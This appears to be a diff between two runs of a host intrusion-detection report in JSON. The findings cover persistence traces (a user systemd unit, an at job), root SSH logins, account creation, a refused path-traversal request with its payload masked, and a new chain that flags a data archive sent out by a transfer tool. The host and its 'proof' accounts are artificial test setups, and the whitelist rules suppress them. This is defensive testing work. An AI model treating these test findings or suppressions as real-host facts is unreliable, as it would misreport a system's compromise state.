+      "text": "added: /home/USER-2-0000/.bash_logout: accounts=['USER-2-0000'] ctime=2026-12-20T18:29:26.034680+00:00 gid=1002 home=/home/USER-2-0000 inode=135090 mode=0644 mtime=2024-04-30T11:28:08+00:00 record=home_startup_file sha256=2584c4ba8b0d2a52d94023f420b7e356a1b1a3f2291ad5eba06683d58c48570d size=18 type=- uid=1002"
      },
      {
       "where": "startup, since the baseline",
-      "text": "added: /home/USER-2-0000/.bash_profile: accounts=['USER-2-0000'] ctime=2026-10-29T15:52:06.514921+00:00 gid=1002 home=/home/USER-2-0000 inode=265985 mode=0644 mtime=2024-04-30T11:28:08+00:00 record=home_startup_file sha256=28bc81aadfd6e6639675760dc11dddd4ed1fcbd08f423224a93c09802552b87e size=141 type=- uid=1002"
+      "text": "added: /home/USER-2-0000/.bash_profile: accounts=['USER-2-0000'] ctime=2026-12-20T18:29:26.034680+00:00 gid=1002 home=/home/USER-2-0000 inode=135091 mode=0644 mtime=2024-04-30T11:28:08+00:00 record=home_startup_file sha256=28bc81aadfd6e6639675760dc11dddd4ed1fcbd08f423224a93c09802552b87e size=141 type=- uid=1002"
      },
      {
       "where": "startup, since the baseline",
-      "text": "added: /home/USER-2-0000/.bashrc: accounts=['USER-2-0000'] ctime=2026-10-29T15:52:06.515921+00:00 gid=1002 home=/home/USER-2-0000 inode=265988 mode=0644 mtime=2024-04-30T11:28:08+00:00 record=home_startup_file sha256=b152cd21940a5775052414906ab7473a62b69da2300bbf541ce8e10f00c487d5 size=492 type=- uid=1002"
+      "text": "added: /home/USER-2-0000/.bashrc: accounts=['USER-2-0000'] ctime=2026-12-20T18:29:26.035680+00:00 gid=1002 home=/home/USER-2-0000 inode=135092 mode=0644 mtime=2024-04-30T11:28:08+00:00 record=home_startup_file sha256=b152cd21940a5775052414906ab7473a62b69da2300bbf541ce8e10f00c487d5 size=492 type=- uid=1002"
+     },
+     {
+      "where": "startup, since the baseline",
+      "text": "added: /home/USER-3-0000/.bash_logout: accounts=['USER-3-0000'] ctime=2026-12-20T18:29:26.120680+00:00 gid=1003 home=/home/USER-3-0000 inode=135096 mode=0644 mtime=2024-04-30T11:28:08+00:00 record=home_startup_file sha256=2584c4ba8b0d2a52d94023f420b7e356a1b1a3f2291ad5eba06683d58c48570d size=18 type=- uid=1003"
+     },
+     {
+      "where": "startup, since the baseline",
+      "text": "added: /home/USER-3-0000/.bash_profile: accounts=['USER-3-0000'] ctime=2026-12-20T18:29:26.120680+00:00 gid=1003 home=/home/USER-3-0000 inode=135097 mode=0644 mtime=2024-04-30T11:28:08+00:00 record=home_startup_file sha256=28bc81aadfd6e6639675760dc11dddd4ed1fcbd08f423224a93c09802552b87e size=141 type=- uid=1003"
+     },
+     {
+      "text": "… and 1 more"
      }
     ],
     "uncertain": null,
@@ -1908,7 +2065,7 @@
    }
   },
   {
-   "id": "F-65",
+   "id": "F-70",
    "check": "account.log_changes",
    "variant": "created",
    "band": "info",
@@ -1925,18 +2082,18 @@
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-10-29T15:50:21",
+      "when": "2026-12-20T18:24:13",
       "where": "auth_journal",
       "text": "new user: name=apache, UID=48, GID=48, home=/usr/share/httpd, shell=/sbin/nologin, from=none"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:50:21.172464+00:00",
-    "last_seen": "2026-10-29T15:50:21.172464+00:00"
+    "first_seen": "2026-12-20T18:24:13.866649+00:00",
+    "last_seen": "2026-12-20T18:24:13.866649+00:00"
    }
   },
   {
-   "id": "F-66",
+   "id": "F-71",
    "check": "account.log_changes",
    "variant": "group_created",
    "band": "info",
@@ -1953,18 +2110,18 @@
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-10-29T15:50:21",
+      "when": "2026-12-20T18:24:13",
       "where": "auth_journal",
       "text": "new group: name=apache, GID=48"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:50:21.143539+00:00",
-    "last_seen": "2026-10-29T15:50:21.143539+00:00"
+    "first_seen": "2026-12-20T18:24:13.832885+00:00",
+    "last_seen": "2026-12-20T18:24:13.832885+00:00"
    }
   },
   {
-   "id": "F-67",
+   "id": "F-72",
    "check": "account.log_changes",
    "variant": "group_created",
    "band": "info",
@@ -1981,18 +2138,18 @@
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-10-29T15:50:20",
+      "when": "2026-12-20T18:24:13",
       "where": "auth_journal",
-      "text": "new group: name=nginx, GID=995"
+      "text": "new group: name=nginx, GID=994"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:50:20.934007+00:00",
-    "last_seen": "2026-10-29T15:50:20.934007+00:00"
+    "first_seen": "2026-12-20T18:24:13.577252+00:00",
+    "last_seen": "2026-12-20T18:24:13.577252+00:00"
    }
   },
   {
-   "id": "F-68",
+   "id": "F-73",
    "check": "account.log_changes",
    "variant": "group_created",
    "band": "info",
@@ -2009,18 +2166,18 @@
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-10-29T15:50:07",
+      "when": "2026-12-20T18:23:59",
       "where": "auth_journal",
       "text": "new group: name=postdrop, GID=90"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:50:07.838428+00:00",
-    "last_seen": "2026-10-29T15:50:07.838428+00:00"
+    "first_seen": "2026-12-20T18:23:59.406720+00:00",
+    "last_seen": "2026-12-20T18:23:59.406720+00:00"
    }
   },
   {
-   "id": "F-69",
+   "id": "F-74",
    "check": "account.log_changes",
    "variant": "group_created",
    "band": "info",
@@ -2037,18 +2194,18 @@
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-10-29T15:50:07",
+      "when": "2026-12-20T18:23:59",
       "where": "auth_journal",
       "text": "new group: name=postfix, GID=89"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:50:07.665892+00:00",
-    "last_seen": "2026-10-29T15:50:07.665892+00:00"
+    "first_seen": "2026-12-20T18:23:59.244836+00:00",
+    "last_seen": "2026-12-20T18:23:59.244836+00:00"
    }
   },
   {
-   "id": "F-70",
+   "id": "F-75",
    "check": "account.log_changes",
    "variant": "created",
    "band": "info",
@@ -2065,18 +2222,18 @@
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-10-29T15:50:20",
+      "when": "2026-12-20T18:24:13",
       "where": "auth_journal",
-      "text": "new user: name=nginx, UID=995, GID=995, home=/var/lib/nginx, shell=/sbin/nologin, from=none"
+      "text": "new user: name=nginx, UID=995, GID=994, home=/var/lib/nginx, shell=/sbin/nologin, from=none"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:50:20.960459+00:00",
-    "last_seen": "2026-10-29T15:50:20.960459+00:00"
+    "first_seen": "2026-12-20T18:24:13.604830+00:00",
+    "last_seen": "2026-12-20T18:24:13.604830+00:00"
    }
   },
   {
-   "id": "F-71",
+   "id": "F-76",
    "check": "account.log_changes",
    "variant": "created",
    "band": "info",
@@ -2093,18 +2250,18 @@
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-10-29T15:50:07",
+      "when": "2026-12-20T18:23:59",
       "where": "auth_journal",
       "text": "new user: name=postfix, UID=89, GID=89, home=/var/spool/postfix, shell=/sbin/nologin, from=none"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:50:07.725135+00:00",
-    "last_seen": "2026-10-29T15:50:07.725135+00:00"
+    "first_seen": "2026-12-20T18:23:59.301724+00:00",
+    "last_seen": "2026-12-20T18:23:59.301724+00:00"
    }
   },
   {
-   "id": "F-74",
+   "id": "F-79",
    "check": "account.log_changes",
    "variant": "group_member_added",
    "band": "info",
@@ -2122,18 +2279,18 @@
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-10-29T15:50:07",
+      "when": "2026-12-20T18:23:59",
       "where": "auth_journal",
       "text": "add 'postfix' to group 'mail'"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:50:07.908176+00:00",
-    "last_seen": "2026-10-29T15:50:07.908176+00:00"
+    "first_seen": "2026-12-20T18:23:59.449560+00:00",
+    "last_seen": "2026-12-20T18:23:59.449560+00:00"
    }
   },
   {
-   "id": "F-75",
+   "id": "F-80",
    "check": "account.log_changes",
    "variant": "group_member_added",
    "band": "info",
@@ -2151,18 +2308,18 @@
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-10-29T15:50:07",
+      "when": "2026-12-20T18:23:59",
       "where": "auth_journal",
       "text": "add 'postfix' to shadow group 'mail'"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:50:07.908371+00:00",
-    "last_seen": "2026-10-29T15:50:07.908371+00:00"
+    "first_seen": "2026-12-20T18:23:59.449626+00:00",
+    "last_seen": "2026-12-20T18:23:59.449626+00:00"
    }
   },
   {
-   "id": "F-76",
+   "id": "F-81",
    "check": "persistence.homes",
    "variant": "unit",
    "band": "info",
@@ -2172,15 +2329,15 @@
    "suppressed_by": null,
    "title": "A user's own systemd unit",
    "from_host": {
-    "summary": "/home/USER-3-0000/.config/systemd/user/proof.service",
+    "summary": "/home/USER-4-0000/.config/systemd/user/proof.service",
     "entities": [
-     "path:/home/USER-3-0000/.config/systemd/user/proof.service"
+     "path:/home/USER-4-0000/.config/systemd/user/proof.service"
     ],
     "entities_complete": true,
     "excerpts": [
      {
       "where": "systemd",
-      "text": "/home/USER-3-0000/.config/systemd/user/proof.service: accounts=['USER-3-0000'] ctime=2026-10-29T15:50:04.264927+00:00 gid=0 home=/home/USER-3-0000 inode=264571 mode=0644 mtime=2026-10-29T15:50:04.264927+00:00 nlink=1 record=file sha256=e60d856a4702104ded06244a7ff06f71e2cc2aacc378e7fbba20762a507d56fd size=34 type=- uid=0"
+      "text": "/home/USER-4-0000/.config/systemd/user/proof.service: accounts=['USER-4-0000'] ctime=2026-12-20T18:23:56.333212+00:00 gid=0 home=/home/USER-4-0000 inode=133642 mode=0644 mtime=2026-12-20T18:23:56.333212+00:00 nlink=1 record=file sha256=e60d856a4702104ded06244a7ff06f71e2cc2aacc378e7fbba20762a507d56fd size=34 type=- uid=0"
      }
     ],
     "uncertain": null,
@@ -2189,7 +2346,7 @@
    }
   },
   {
-   "id": "F-77",
+   "id": "F-82",
    "check": "web.exploit",
    "variant": "refused",
    "band": "info",
@@ -2206,18 +2363,18 @@
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-10-29T15:50:23",
+      "when": "2026-12-20T18:24:16",
       "where": "web_logs:/var/log/nginx/access.log",
-      "text": "127.0.0.1 - - [29/Oct/2026:15:50:23 +0000] \"GET /x?f=[MASKED:exploit:traversal] HTTP/1.1\" 404 3332 \"https://ref.example/[MASKED:referrer]\" \"curl/7.76.1\" \"-\""
+      "text": "127.0.0.1 - - [20/Dec/2026:18:24:16 +0000] \"GET /x?f=[MASKED:exploit:traversal] HTTP/1.1\" 404 3332 \"https://ref.example/[MASKED:referrer]\" \"curl/7.76.1\" \"-\""
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:50:23.041747+00:00",
-    "last_seen": "2026-10-29T15:50:23.041747+00:00"
+    "first_seen": "2026-12-20T18:24:16.021686+00:00",
+    "last_seen": "2026-12-20T18:24:16.021686+00:00"
    }
   },
   {
-   "id": "F-78",
+   "id": "F-83",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -2245,7 +2402,7 @@
    }
   },
   {
-   "id": "F-79",
+   "id": "F-84",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -2273,7 +2430,7 @@
    }
   },
   {
-   "id": "F-80",
+   "id": "F-85",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -2301,7 +2458,7 @@
    }
   },
   {
-   "id": "F-81",
+   "id": "F-86",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -2329,7 +2486,7 @@
    }
   },
   {
-   "id": "F-82",
+   "id": "F-87",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -2357,7 +2514,7 @@
    }
   },
   {
-   "id": "F-83",
+   "id": "F-88",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -2385,7 +2542,7 @@
    }
   },
   {
-   "id": "F-84",
+   "id": "F-89",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -2413,7 +2570,7 @@
    }
   },
   {
-   "id": "F-85",
+   "id": "F-90",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -2441,7 +2598,7 @@
    }
   },
   {
-   "id": "F-86",
+   "id": "F-91",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -2469,7 +2626,7 @@
    }
   },
   {
-   "id": "F-87",
+   "id": "F-92",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -2497,7 +2654,7 @@
    }
   },
   {
-   "id": "F-43",
+   "id": "F-45",
    "check": "persistence.at_jobs",
    "variant": null,
    "band": "medium",
@@ -2507,15 +2664,15 @@
    "suppressed_by": "proof-at-job-redhat",
    "title": "A queued at job",
    "from_host": {
-    "summary": "/var/spool/at/a0000101c80f0e (owner UID 0)",
+    "summary": "/var/spool/at/a0000101c93427 (owner UID 0)",
     "entities": [
-     "path:/var/spool/at/a0000101c80f0e"
+     "path:/var/spool/at/a0000101c93427"
     ],
     "entities_complete": true,
     "excerpts": [
      {
       "where": "cron",
-      "text": "/var/spool/at/a0000101c80f0e: content_sha256=f7aa0ad5dc44d32fc26cfc4cf7b208d920282eccebc8affe770cd6428935df29 ctime=2026-10-29T15:50:04.254927+00:00 gid=0 inode=264567 mode=0700 mtime=2026-10-29T15:50:04.254927+00:00 nlink=1 record=file sha256=5ee9cd0758e6bfa0fbe63e23df005eb6a39b92c3f66e085f7dfcf2a0a7406529 size=1434 type=- uid=…"
+      "text": "/var/spool/at/a0000101c93427: content_bytes=601 content_sha256=731873de76eb5abac7c73fcf0a6441d8878cddd4657d942e00b48ad3d9947ef2 ctime=2026-12-20T18:23:56.323212+00:00 gid=0 inode=133638 mode=0700 mtime=2026-12-20T18:23:56.323212+00:00 nlink=1 record=file sha256=99016946fe75ce87012d764f45a10cee7dabc1285e7b6d153311b910c37f3a7b siz…"
      }
     ],
     "uncertain": null,
@@ -2524,7 +2681,7 @@
    }
   },
   {
-   "id": "F-52",
+   "id": "F-54",
    "check": "ssh.login",
    "variant": "root_login",
    "band": "medium",
@@ -2542,18 +2699,18 @@
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-10-29T15:51:21",
+      "when": "2026-12-20T18:28:41",
       "where": "auth_journal",
-      "text": "Accepted publickey for root from 127.0.0.1 port 51716 ssh2: ED25519 KEY-3-0000"
+      "text": "Accepted publickey for root from 127.0.0.1 port 50396 ssh2: ED25519 KEY-3-0000"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:51:21.619723+00:00",
-    "last_seen": "2026-10-29T15:51:21.619723+00:00"
+    "first_seen": "2026-12-20T18:28:41.218771+00:00",
+    "last_seen": "2026-12-20T18:28:41.218771+00:00"
    }
   },
   {
-   "id": "F-53",
+   "id": "F-55",
    "check": "ssh.login",
    "variant": "root_login",
    "band": "medium",
@@ -2563,26 +2720,26 @@
    "suppressed_by": "proof-root-login",
    "title": "A direct root login over SSH",
    "from_host": {
-    "summary": "root from IP-2-0000 (publickey)",
+    "summary": "root from IP-4-0000 (publickey)",
     "entities": [
      "account:root",
-     "address:IP-2-0000"
+     "address:IP-4-0000"
     ],
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-10-29T15:48:12",
+      "when": "2026-12-20T18:22:31",
       "where": "auth_journal",
-      "text": "Accepted publickey for root from IP-2-0000 port 34556 ssh2: ED25519 KEY-4-0000"
+      "text": "Accepted publickey for root from IP-4-0000 port 27874 ssh2: ED25519 KEY-4-0000"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:48:12.176053+00:00",
-    "last_seen": "2026-10-29T15:48:12.176053+00:00"
+    "first_seen": "2026-12-20T18:22:31.217313+00:00",
+    "last_seen": "2026-12-20T18:22:31.217313+00:00"
    }
   },
   {
-   "id": "F-63",
+   "id": "F-68",
    "check": "process.injected",
    "variant": "libffi",
    "band": "low",
@@ -2592,54 +2749,26 @@
    "suppressed_by": "base-firewalld-libffi",
    "title": "A process has libffi code mapped from memory only",
    "from_host": {
-    "summary": "firewalld (pid 624): /memfd:libffi (deleted)",
+    "summary": "firewalld (pid 638): /memfd:libffi (deleted)",
     "entities": [
      "program:firewalld",
-     "pid:624",
+     "pid:638",
      "exe:/usr/bin/python3.9"
     ],
     "entities_complete": true,
     "excerpts": [
      {
       "where": "running process",
-      "text": "pid=624 ppid=1 comm=firewalld exe=/usr/bin/python3.9 cmdline=/usr/bin/python3 -s /usr/sbin/firewalld --nofork --nopid uids=[0, 0, 0, 0] start_time=2026-10-29T15:48:03.610000+00:00 cwd=/"
+      "text": "pid=638 ppid=1 comm=firewalld exe=/usr/bin/python3.9 cmdline=/usr/bin/python3 -s /usr/sbin/firewalld --nofork --nopid uids=[0, 0, 0, 0] start_time=2026-12-20T18:22:14.870000+00:00 cwd=/"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:48:03.610000+00:00",
-    "last_seen": "2026-10-29T15:48:03.610000+00:00"
+    "first_seen": "2026-12-20T18:22:14.870000+00:00",
+    "last_seen": "2026-12-20T18:22:14.870000+00:00"
    }
   },
   {
-   "id": "F-72",
-   "check": "account.log_changes",
-   "variant": "created",
-   "band": "info",
-   "category": "compromise indicator",
-   "new": false,
-   "contribution": 0.0,
-   "suppressed_by": "proof-USER-3-0000-account",
-   "title": "An account or group was changed (from the logs)",
-   "from_host": {
-    "summary": "created: USER-3-0000 UID 1001 (before the baseline)",
-    "entities": [
-     "account:USER-3-0000"
-    ],
-    "entities_complete": true,
-    "excerpts": [
-     {
-      "when": "2026-10-29T15:50:04",
-      "where": "auth_journal",
-      "text": "new user: name=USER-3-0000, UID=1001, GID=1001, home=/home/USER-3-0000, shell=/bin/bash, from=none"
-     }
-    ],
-    "uncertain": null,
-    "first_seen": "2026-10-29T15:50:04.200782+00:00",
-    "last_seen": "2026-10-29T15:50:04.200782+00:00"
-   }
-  },
-  {
-   "id": "F-73",
+   "id": "F-77",
    "check": "account.log_changes",
    "variant": "created",
    "band": "info",
@@ -2649,21 +2778,49 @@
    "suppressed_by": "proof-USER-4-0000-account",
    "title": "An account or group was changed (from the logs)",
    "from_host": {
-    "summary": "created: USER-4-0000 UID 1000 (before the baseline)",
+    "summary": "created: USER-4-0000 UID 1001 (before the baseline)",
     "entities": [
      "account:USER-4-0000"
     ],
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-10-29T15:49:58",
+      "when": "2026-12-20T18:23:56",
       "where": "auth_journal",
-      "text": "new user: name=USER-4-0000, UID=1000, GID=1000, home=/home/USER-4-0000, shell=/bin/sh, from=none"
+      "text": "new user: name=USER-4-0000, UID=1001, GID=1001, home=/home/USER-4-0000, shell=/bin/bash, from=none"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-10-29T15:49:58.698342+00:00",
-    "last_seen": "2026-10-29T15:49:58.698342+00:00"
+    "first_seen": "2026-12-20T18:23:56.247732+00:00",
+    "last_seen": "2026-12-20T18:23:56.247732+00:00"
+   }
+  },
+  {
+   "id": "F-78",
+   "check": "account.log_changes",
+   "variant": "created",
+   "band": "info",
+   "category": "compromise indicator",
+   "new": false,
+   "contribution": 0.0,
+   "suppressed_by": "proof-USER-5-0000-account",
+   "title": "An account or group was changed (from the logs)",
+   "from_host": {
+    "summary": "created: USER-5-0000 UID 1000 (before the baseline)",
+    "entities": [
+     "account:USER-5-0000"
+    ],
+    "entities_complete": true,
+    "excerpts": [
+     {
+      "when": "2026-12-20T18:23:51",
+      "where": "auth_journal",
+      "text": "new user: name=USER-5-0000, UID=1000, GID=1000, home=/home/USER-5-0000, shell=/bin/sh, from=none"
+     }
+    ],
+    "uncertain": null,
+    "first_seen": "2026-12-20T18:23:51.110193+00:00",
+    "last_seen": "2026-12-20T18:23:51.110193+00:00"
    }
   }
  ],
@@ -2686,6 +2843,15 @@
     "F-27"
    ],
    "account": "apache"
+  },
+  {
+   "chain": "data-gathered-sent",
+   "title": "A large archive in a scratch place, and a transfer tool talking out, by one account",
+   "findings": [
+    "F-64",
+    "F-65"
+   ],
+   "account": "USER-3-0000"
   }
  ],
  "whitelist_rules": [
@@ -2711,23 +2877,23 @@
    "expires": "never"
   },
   {
-   "id": "proof-USER-3-0000-account",
-   "layer": "host HOST-1-0000",
-   "match": {
-    "check": "account.log_changes",
-    "account": "USER-3-0000"
-   },
-   "reason": "The proof creates USER-3-0000 to give the persistence modules something to find.",
-   "expires": "never"
-  },
-  {
    "id": "proof-USER-4-0000-account",
    "layer": "host HOST-1-0000",
    "match": {
     "check": "account.log_changes",
     "account": "USER-4-0000"
    },
-   "reason": "The proof creates the USER-4-0000 account, as docs/USER-4-0000-account.md sets it up.",
+   "reason": "The proof creates USER-4-0000 to give the persistence modules something to find.",
+   "expires": "never"
+  },
+  {
+   "id": "proof-USER-5-0000-account",
+   "layer": "host HOST-1-0000",
+   "match": {
+    "check": "account.log_changes",
+    "account": "USER-5-0000"
+   },
+   "reason": "The proof creates the USER-5-0000 account, as docs/USER-5-0000-account.md sets it up.",
    "expires": "never"
   },
   {
@@ -2750,6 +2916,8 @@
  },
  "address_kinds": {
   "IP-1-0000": "link-local",
-  "IP-2-0000": "private or reserved"
+  "IP-2-0000": "private or reserved",
+  "IP-3-0000": "private or reserved",
+  "IP-4-0000": "private or reserved"
  }
 }
